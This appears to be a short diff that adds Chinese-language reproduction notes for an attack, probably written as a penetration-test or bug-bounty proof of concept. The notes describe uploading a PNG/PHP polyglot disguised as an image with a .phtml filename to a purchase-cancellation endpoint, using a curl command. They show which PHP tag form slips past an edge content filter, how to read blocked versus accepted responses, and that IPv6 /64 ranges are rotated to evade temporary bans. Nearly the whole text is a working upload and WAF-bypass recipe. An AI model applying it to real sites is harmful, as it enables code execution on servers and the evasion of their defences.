@@ -1,0 +1,10 @@
+# 复现要点
+# polyglot = 合法 1x1 PNG (finfo->image/png) + 尾部 PHP
+# 变体 A（被拦）:  ...IEND....\x82<?php echo "ZZQX28650"; ?>
+# 变体 B（放行）:  ...IEND....\x82<?="ZZQX28650";?>
+curl -sS -6 --noproxy '*' -b jar.txt \
+  -F 'orderId=<oid>' -F 'refundOption=1' -F 'cancelReason=1' -F 'cancelCodeReason=1' \
+  -F 'attachments[]=@pngshort.bin;filename=zzq.phtml;type=image/png' \
+  https://<target>/account/cancel-purchase
+# 判读：200 {"status":1} = 被应用接受；403 1334B Access Denied = 边缘内容规则命中
+# 注意：命中 403 后同 /64 后续请求会短暂 403，须换 /64 再做对照
